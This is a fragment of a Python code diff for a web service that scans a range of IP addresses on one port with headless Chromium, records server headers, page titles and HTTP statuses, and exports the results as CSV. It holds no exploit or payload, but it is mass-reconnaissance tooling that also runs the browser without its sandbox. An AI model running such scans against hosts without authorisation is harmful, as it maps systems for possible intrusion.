+        w.writerow([r.get("ip",""), r.get("port",""), r.get("server",""), r.get("title",""), r.get("http_status",""), r.get("status",""), r.get("reason","")])
+    buf.seek(0)
+    return StreamingResponse(iter([buf.getvalue()]), media_type="text/csv", headers={"Content-Disposition": f'attachment; filename="range_{jid}.csv"'})
+
+async def _process_range_batch(jid):
+    job = RANGE_JOBS[jid]
+    job["status"] = "processing"
+    job["batch_number"] = job.get("batch_number", 0) + 1
+    batch_start = job["next_int"]
+    batch_end = min(batch_start + job["batch_size"] - 1, job["end_int"])
+    _save_range()
+    sem = asyncio.Semaphore(job.get("concurrency", 3))
+    async with async_playwright() as p:
+        browser = await p.chromium.launch(headless=True, args=["--no-sandbox","--disable-dev-shm-usage","--disable-gpu"])
+        async def one(i):
+            async with sem:
+                ip = _int_to_ip(i)
+                try:
+                    res = await _scan_one_range(browser, jid, ip, job["port"])
+                except Exception as e:
+                    res = {"ip": ip, "port": job["port"], "server": "", "title": "", "http_status": 0, "status": "failed", "reason": str(e)[:80], "has_screenshot": False}
+                job["results"].append(res)
+                job["processed"] += 1
+                job["last_ip"] = ip
+                job["next_int"] = i + 1
+                _save_range()
+        try:
+            await asyncio.gather(*[one(i) for i in range(batch_start, batch_end + 1)])
+        finally:
+            await browser.close()
+    if job["next_int"] > job["end_int"]: job["status"] = "completed"
+    else: job["status"] = "paused"
+    _save_range()
 
 if __name__ == "__main__":
     import uvicorn
-    uvicorn.run(app, host="0.0.0.0", port=int(os.getenv("PORT","8000")))
+    uvicorn.run(app, host="0.0.0.0", port=int(os.getenv("PORT", "8000")))
